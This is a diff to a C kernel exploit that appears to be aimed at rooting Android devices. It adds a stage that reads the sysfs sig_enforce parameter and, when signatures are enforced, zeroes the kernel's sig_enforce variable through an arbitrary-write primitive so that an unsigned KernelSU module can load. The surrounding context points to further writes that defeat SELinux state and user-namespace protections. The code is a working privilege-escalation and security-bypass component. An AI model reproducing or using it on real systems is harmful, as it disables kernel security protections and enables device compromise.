@@ -130,6 +130,9 @@ static unsigned g_selinux_initialized_off = 2;
 #define COPY_PROCESS_LOW21 (g_kbuild->copy_process_low21)
 #define SELINUX_STATE_STATIC (g_kbuild->selinux_state)
 #define PANIC_ON_WARN_STATIC (g_kbuild->panic_on_warn)
+/* kernel.symbols.sig_enforce resolved VA; 0 = absent (skip W1s). */
+static unsigned long long g_sig_enforce;
+#define SIG_ENFORCE_STATIC (g_sig_enforce)
 #define ROOT_USER_STATIC (g_kbuild->root_user)
 #define INIT_USER_NS_STATIC (g_kbuild->init_user_ns)
 #define INIT_UCOUNTS_STATIC (g_kbuild->init_ucounts)
@@ -3588,6 +3591,25 @@ static int read_enforce(void)
     return value;
 }
 
+/* /sys/module/module/parameters/sig_enforce: 1 = module signatures enforced
+ * (CONFIG_MODULE_SIG_FORCE / module.sig_enforce=1), 0 = not enforced, -1 =
+ * unreadable (missing parameter is "not enforced", like the native W1s). */
+static int read_sig_enforce_quiet(void)
+{
+    FILE *f = fopen("/sys/module/module/parameters/sig_enforce", "r");
+    int c;
+
+    if (!f)
+        return errno == ENOENT ? 0 : -1;
+    c = fgetc(f);
+    fclose(f);
+    if (c == 'Y' || c == 'y' || c == '1')
+        return 1;
+    if (c == 'N' || c == 'n' || c == '0')
+        return 0;
+    return -1;
+}
+
 struct plant_res
 {
     unsigned long long A;
@@ -6121,6 +6143,7 @@ int main(int argc, char **argv)
              profile.has_fake ? "present" : "absent");
         g_selinux_enforcing_off = profile.selinux_enforcing_off;
         g_selinux_initialized_off = profile.selinux_initialized_off;
+        g_sig_enforce = profile.sig_enforce;
     }
     else
     {
@@ -6330,6 +6353,43 @@ int main(int argc, char **argv)
             }
             if (!sel_ok)
                 park_forever("selinux ptr write failed");
+        }
+        /* W1s: clear CONFIG_MODULE_SIG_FORCE's sig_enforce with one 8-byte
+         * zero write before the handoff script loads the unsigned KSU LKM
+         * (the same stage the native backend runs after W1).  The write is
+         * only needed when sysfs reads enforced; a missing profile target
+         * or an unreadable/missing parameter skips it.  Best-effort like
+         * W1s: a miss warns and leaves the handoff its own failure path. */
+        if (!SIG_ENFORCE_STATIC)
+            logf("[+] sig_enforce target absent; skipping W1s\n");
+        else {
+            int sig_state = read_sig_enforce_quiet();
+
+            if (sig_state == 1)
+            {
+                int sig_ok = 0;
+
+                logf("[+] sig_enforce write target=%#llx\n",
+                     SIG_ENFORCE_STATIC + g_slide);
+                for (int a = 0; a < 3 && !sig_ok; a++)
+                {
+                    if (stage_write(SIG_ENFORCE_STATIC + g_slide, 0,
+                                    "sig_enforce", raw, NULL))
+                        break;
+                    sig_ok = read_sig_enforce_quiet() == 0;
+                    if (!sig_ok)
+                        logf("[!] sig_enforce still enforced after the write; "
+                             "replanting\n");
+                }
+                if (sig_ok)
+                    logf("[+] sig_enforce cleared\n");
+                else
+                    logf("[!] sig_enforce write did not verify; continuing\n");
+            }
+            else if (sig_state < 0)
+                logf("[!] sig_enforce unreadable; skipping W1s\n");
+            else
+                logf("[+] sig_enforce not enforced; skipping W1s\n");
         }
         if (read_panic_on_warn() != 0)
         {
